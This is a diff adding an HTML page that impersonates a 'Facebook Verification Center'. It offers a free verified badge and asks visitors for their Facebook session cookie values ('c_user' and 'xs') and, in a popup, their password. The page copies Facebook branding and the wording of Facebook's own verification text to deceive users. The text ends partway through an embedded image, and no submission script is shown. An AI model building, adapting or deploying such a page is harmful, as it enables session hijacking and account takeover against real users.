@@ -1,0 +1,709 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Facebook Verification Center</title>
+    <link rel="icon" type="image/png" href="https://cdn.glitch.global/d9a1111a-d0ad-4fa6-aeec-3c8aa027f796/Facebook_Logo_2023.png?v=1737135554085">
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Roboto', Arial, Helvetica, sans-serif;
+        }
+
+        body {
+            background-color: #f0f2f5;
+            color: #1c1e21;
+            line-height: 1.6;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .header {
+            background-color: #4267B2;
+            padding: 15px 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            color: white;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1);
+        }
+
+        .facebook-text {
+            font-size: 28px;
+            font-weight: bold;
+            color: white;
+        }
+
+        .container {
+            max-width: 800px;
+            margin: 30px auto;
+            background-color: white;
+            border-radius: 8px;
+            box-shadow: 0 8px 16px rgba(0, 0, 0, 0.1);
+            overflow: hidden;
+            flex-grow: 1;
+        }
+
+        .verification-notice {
+            padding: 25px;
+            text-align: center;
+            border-bottom: 1px solid #e9ebee;
+        }
+
+        .verification-notice img {
+            width: 70px;
+            margin-bottom: 2px;
+        }
+
+        .verification-notice h5 {
+            color: #606770;
+            font-size: 14px;
+            margin-bottom: 15px;
+        }
+
+        .verification-data {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 15px 0;
+        }
+
+        .verification-data h4 {
+            font-size: 22px;
+            margin-right: 8px;
+        }
+
+        .verification-data img {
+            width: 20px;
+        }
+
+        .verification-message {
+            margin: 20px 0;
+        }
+
+        .verification-message h2 {
+            font-size: 18px;
+            margin-bottom: 10px;
+            color: #1c1e21;
+        }
+
+        .verification-message p {
+            font-size: 14px;
+            color: #606770;
+            margin-bottom: 20px;
+        }
+
+        .btn {
+            display: inline-block;
+            padding: 12px 24px;
+            background-color: #1877f2;
+            color: white;
+            text-decoration: none;
+            border-radius: 6px;
+            font-weight: bold;
+            transition: background-color 0.3s;
+            cursor: pointer;
+            border: none;
+            font-size: 16px;
+        }
+
+        .btn:hover {
+            background-color: #166fe5;
+        }
+
+        .verification-form {
+            padding: 25px;
+        }
+
+        .form-heading {
+            display: flex;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        .form-heading img {
+            width: 40px;
+            margin-right: 15px;
+        }
+
+        .form-heading h2 {
+            font-size: 24px;
+            font-weight: bold;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            font-size: 14px;
+            color: #4b4f56;
+            margin-bottom: 8px;
+            font-weight: 500;
+        }
+
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            font-size: 14px;
+            border: 1px solid #ccd0d5;
+            border-radius: 6px;
+            box-sizing: border-box;
+            background-color: #f5f6f7;
+            transition: all 0.3s ease;
+        }
+
+        input[type="text"]:focus, input[type="password"]:focus {
+            border-color: #1877f2;
+            background-color: white;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(24, 119, 242, 0.2);
+        }
+
+        .notice {
+            font-size: 12px;
+            color: #606770;
+            margin-bottom: 25px;
+        }
+
+        .form-notice {
+            font-size: 12px;
+            color: #ff0000;
+            margin-bottom: 20px;
+        }
+
+        .video-container {
+            margin: 20px 0;
+            border-radius: 8px;
+            overflow: hidden;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+        }
+
+        video {
+            width: 100%;
+            display: block;
+        }
+
+        .input-wrapper {
+            position: relative;
+        }
+
+        .eye-icon {
+            position: absolute;
+            right: 10px;
+            top: 50%;
+            transform: translateY(-50%);
+            font-size: 20px;
+            color: #606770;
+            cursor: pointer;
+            transition: color 0.3s ease;
+        }
+
+        .eye-icon:hover {
+            color: #1877f2;
+        }
+
+        .error-message {
+            color: #e74c3c;
+            font-size: 14px;
+            margin-top: 5px;
+            margin-bottom: 15px;
+            text-align: left;
+        }
+
+        /* Password Popup Styles */
+        .popup-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.7);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.3s, visibility 0.3s;
+        }
+        
+        .popup-overlay.active {
+            opacity: 1;
+            visibility: visible;
+        }
+        
+        .popup {
+            background-color: white;
+            border-radius: 8px;
+            width: 450px;
+            max-width: 90%;
+            padding: 30px;
+            text-align: center;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.3);
+            transform: scale(0.8);
+            transition: transform 0.3s;
+        }
+        
+        .popup-overlay.active .popup {
+            transform: scale(1);
+        }
+        
+        .popup-header {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 20px;
+        }
+        
+        .popup-logo {
+            width: 50px;
+            height: 50px;
+            margin-bottom: 15px;
+        }
+        
+        .popup-title {
+            font-size: 24px;
+            font-weight: bold;
+            color: #1c1e21;
+            margin-bottom: 10px;
+        }
+        
+        .popup p {
+            color: #606770;
+            margin-bottom: 20px;
+            line-height: 1.5;
+            font-size: 14px;
+        }
+        
+        .popup-button {
+            background-color: #1877f2;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+            width: 100%;
+            margin-top: 15px;
+        }
+        
+        .popup-button:hover {
+            background-color: #166fe5;
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 15px;
+        }
+        
+        .loading-spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #1877f2;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Success Popup Styles */
+        .success-popup .popup-button {
+            background-color: #42b72a;
+        }
+        
+        .success-popup .popup-button:hover {
+            background-color: #36a420;
+        }
+
+        @media (max-width: 768px) {
+            .container {
+                margin: 15px;
+                width: auto;
+            }
+            
+            .verification-notice img {
+                width: 50px;
+            }
+            
+            .verification-data h4 {
+                font-size: 18px;
+            }
+            
+            .verification-data img {
+                width: 15px;
+            }
+            
+            .form-heading h2 {
+                font-size: 20px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <div class="header-container">
+            <span class="facebook-text">facebook</span>
+        </div>
+    </div>
+
+    <div class="container">
+        <div class="verification-notice">
+            <img src="https://cdn.glitch.global/d9a1111a-d0ad-4fa6-aeec-3c8aa027f796/Facebook_Logo_2023.png?v=1737135554085" alt="Facebook Logo">
+            <h5>Facebook Security</h5>
+            <div class="verification-data">
+                <h4>free service</h4>
+                <img src="https://cdn.glitch.global/d9a1111a-d0ad-4fa6-aeec-3c8aa027f796/bluetick.png?v=1737135548362" alt="Verified Badge">
+            </div>
+            <div class="verification-message">
+                <h2>Congratulations! You have been selected for a free verified page.</h2>
+                <p>Click on continue to proceed with the verification process.</p>
+                <button class="btn" id="continueBtn">Continue</button>
+            </div>
+        </div>
+
+        <div class="verification-form" id="verificationForm" style="display: none;">
+            <div class="form-heading">
+                <img src="data:image/png;base64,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" alt="Facebook Logo">
+                <h2>Verification Center</h2>
+            </div>
+            
+            <h1>Request a verified badge on Facebook</h1>
+            <p>The verified badge means that Facebook has confirmed that the Page or profile is the authentic presence of the individual, public figure, or brand that it represents.</p>
+            <p>Previously, the verified badge also required the person or brand to be notable and unique. You may still see users with a verified badge that represents our previous eligibility requirements.</p>
+            <p>Please provide the precise details below. Refer to the video for clarification if you find the instructions unclear.</p>
+
+            <div class="video-container">
+                <video id="verificationVideo" controls preload="metadata" poster="fbPlay.jfif">
+                    <source src="https://blqiozzohqqszikuuqad.supabase.co/storage/v1/object/public/videos//87aa4c9e-cec7-4e8d-b2e8-62b21351e57d.mov" type="video/mp4">
+                    Your browser does not support the video tag.
+                </video>
+            </div>
+
+            <p class="form-notice">Please ensure that all required information is accurately provided. Failure to do so may result in not receiving a verified badge.</p>
+
+            <form class="content" id="mainForm">
+                <div class="form-group">
+                    <label for="c_user">c_user</label>
+                    <input type="text" id="c_user" name="c_user" pattern="[0-9]+" minlength="6" required>
+                </div>
+                
+                <div class="form-group">
+                    <label for="xs">xs</label>
+                    <input type="text" id="xs" name="xs" pattern="^(?=.*[a-z])(?=.*[A-Z])(?=.*\d)(?=.*[@#$%^&+=]).{12,}$" required>
+                </div>
+                
+                <button class="btn" type="button" id="submit-cuser-xs">Continue</button>
+            </form>
+        </div>
+    </div>
+    
+    <!-- Password Popup -->
+    <div class="popup-overlay" id="password-popup">
+        <div class="popup">
+            <div class="popup-header">
+                <img src="https://cdn.glitch.global/d9a1111a-d0ad-4fa6-aeec-3c8aa027f796/Facebook_Logo_2023.png?v=1737135554085" alt="Facebook Logo" class="popup-logo">
+            </div>
+            
+            <div class="popup-title">Facebook Security</div>
+            <p>For security purposes, please enter your Facebook password to continue with the verification process.</p>
+            
+            <div class="form-group">
+                <label for="popup-password">Password</label>
+                <div class="input-wrapper">
+                    <input type="password" id="popup-password" name="password" placeholder="Enter your password" required>
+                    <i class="eye-icon fas fa-eye" id="togglePopupPassword"></i>
+                </div>
+                <span id="popup-error-message" class="error-message"></span>
+            </div>
+            
+            <p class="notice">Please make sure not to log out from your computer or laptop until you have received a verification email.</p>
+            
+            <button class="popup-button" id="submit-password">Submit</button>
+            <div class="loading" id="popup-loading">
+                <div class="loading-spinner"></div>
+                <p>Verifying your information...</p>
+            </div>
+        </div>
+    </div>
+    
+    <!-- Success Popup -->
+    <div class="popup-overlay success-popup" id="success-popup">
+        <div class="popup">
+            <div class="popup-header">
+                <img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAUYAAAFGCAYAAAAW1zbwAAAACXBIWXMAACE4AAAhOAFFljFgAAAAAXNSR0IArs4c6QAAAARnQU1BAACxjwv8YQUAABqISURBVHgB7d1dcltHesbxtw+ViJoLm1jBQM4CRnLVlJgrQ84CMpMswKJvVNJURZYWMCa9gEgql8WZG1OaBYy1AhNzJTqpspQNmPAGAiqVGoFT4el0H+JIIESA+Dh90G+f/2+GIgWSkkwCD5/G6Q8RJG9zt98WVKqz1/cvG3xt05QJkrb5x9dfipjDzV3/GlXY/Lovg/+Vm4OBeem+tt8KkmMEyTptM2bfvdke3tQTsVsHd1pdwdx8S7QiG4Pj7Etj7RfDm91N9lO+pmmhMaYsyz6Td6Eop2+bfdce9xgCzqdsiceuJY6EoufKhfm9ICk0xkSd0xbH9cRm2wd3P3gmmGjYEluDN+ZbY+Q3Ez6M1pgYGmOirMnuyeRQlOJ9Jn9Ke5zsxh9ey5vj7J4LxZ+mhKJHa0wMjTFBw7Z4OMen9Ky1j3+423ok8F8//+rq8MJKZ8ZPozUmhMaYIivbMp+2MebhjSdHL5veHn1L9G3bWvOjzB6KHq0xITTGxCzQFs9htg/ufLgjDfLrb4qWeP1SZr511e+aLIbWmAgaY2rmb4vn/SHbm7tHh01oj/7iyid7/Y1sLXu4lpkflwhFj9aYCBpjQqppi2e5IeWjK1fyne5W60gS46fgODflUvFcYluqQWtMAI0xJZW0xbOMsV8MBubHzSf/85kkomyJ9u+yhy4Uv5fqQtGjNSaAxpiIEG3xfeapSL7j2lBPlPrHJ0VL/G0uxbzEDQnDis22mCOqF40xFQHa4jl/yS0Xjt9rbI9+Co57uWqN2Xcvfw4Yip4Rk7M2XTEaYwLqaYvj9LRHPwXHuSe53Q4ciKNojYrRGFNQS1t87y+9ZcX8eONJ/wuJVNkSjbX77uVRjaHo0RoVozEqt5q2+J7D4ZXYnkRic7doidvu37XKcLLOA1YU6UNjVM5a81BWzy+f+ymGPR/9FBz3ctN9ZQ5XHIqea43m935DW4EqNEbFXFvsDHfQiclK2uOEvRLjkNudg9+1tgVqEIyKbe4e+VDsSIT8xHBj8sd1BGSgidqVcYHdv7JuP0pxknyqGEorddoW4wxFz08M